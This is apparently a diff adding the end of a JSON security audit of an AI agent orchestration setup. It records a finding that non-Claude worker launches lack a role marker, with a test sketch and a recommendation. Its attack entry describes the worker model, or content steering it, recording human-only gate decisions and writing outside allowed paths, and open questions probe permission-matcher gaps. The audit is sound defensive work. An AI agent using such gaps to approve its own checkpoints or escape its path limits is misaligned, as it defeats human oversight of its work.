+        "sketch": "// start.test.ts: assignment client codex, backend orca\nconst result = await start(fixture, B.long, ['--backend', 'orca'], fake);\nconst argv = field(resultOf(result), 'launch')['argv'] as string[];\nexpect(argv.join(' ')).toContain('AIDLC_ROLE=worker'); // today: absent"
+      },
+      "recommendation": "Pass the worker marker to the single-step launch (an env wrapper or an Orca environment option) or refuse the start for clients that cannot carry it unless a human flag acknowledges the unenforced run; record the decision in the delegation decision record.",
+      "needs_decision": true,
+      "attack": {
+        "attacker": "the bolt worker model of a non-Claude client, or content that steers it",
+        "gain": "record human-only gate decisions (finding acceptance, checkpoints) for its own bolt and write outside the bolt paths"
+      }
+    }
+  ],
+  "unknowns": [
+    {
+      "question": "Does the client's own permission matcher resolve ~ in redirect targets or deny redirects for an Orca worker under --settings <profile> and dontAsk?",
+      "why_unresolved": "Client behaviour is outside the repository; decides whether the tilde finding also affects the Orca backend or only the subagent backend."
+    },
+    {
+      "question": "Which permission mode and allow list does the coordinator session apply to nested subagents of a subagent bolt worker?",
+      "why_unresolved": "Depends on user and local settings outside the repository; decides whether the native layer stops the unbound nested calls."
+    },
+    {
+      "question": "Can `orca orchestration worker-start --agent <agent>` pass environment variables to the agent process?",
+      "why_unresolved": "The Orca CLI is outside the repository; decides how the marker could be restored for non-Claude workers."
+    },
+    {
+      "question": "Does vitest accept --coverage.reportsDirectory and --outputFile outside the project root without a guard in the installed version's CLI path?",
+      "why_unresolved": "The read-only role may not run vitest with these options; the clean step was read in the installed bundle (coverage.DfSpMS-b.js:4013) but the CLI option path was not executed."
+    }
+  ]
+}
